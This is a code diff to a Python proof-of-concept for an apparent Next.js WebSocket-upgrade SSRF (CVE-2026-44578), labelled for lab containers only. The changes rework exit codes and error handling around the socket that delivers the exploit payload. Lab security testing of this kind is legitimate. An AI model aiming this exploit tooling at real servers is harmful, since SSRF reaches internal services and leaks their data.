@@ -2,7 +2,11 @@
 """Raw-socket PoC for CVE-2026-44578 (Next.js WebSocket upgrade SSRF).
 
 Lab use ONLY against the self-hosted containers started by docker-compose.vuln.yml.
-Exit codes: 0 = leaked fake internal data (vulnerable), 2 = blocked/no leak, 1 = usage/runtime error.
+Exit codes:
+  0 = leaked fake internal data (vulnerable)
+  2 = connected and blocked / no leak (safe)
+  3 = network / connection error before payload delivery (environment error)
+  1 = usage / runtime error
 """
 
 import argparse
@@ -64,7 +68,13 @@ def main() -> int:
         )
 
     try:
-        with socket.create_connection((host, port), timeout=args.timeout) as sock:
+        sock = socket.create_connection((host, port), timeout=args.timeout)
+    except OSError as exc:
+        print(f"[ERROR] connection failed before payload delivery: {exc}")
+        return 3
+
+    try:
+        with sock:
             sock.settimeout(args.timeout)
             sock.sendall(build_payload(args.ssrf_target, args.path, host_header))
             chunks = []
@@ -73,13 +83,15 @@ def main() -> int:
                     data = sock.recv(65536)
                 except socket.timeout:
                     break
+                except ConnectionResetError:
+                    break
                 if not data:
                     break
                 chunks.append(data)
         raw = b"".join(chunks)
     except OSError as exc:
-        print(f"[SAFE] connection failed/closed: {exc}")
-        return 2
+        print(f"[ERROR] socket I/O error: {exc}")
+        return 3
 
     text = raw.decode("utf-8", errors="replace")
     if not args.quiet:
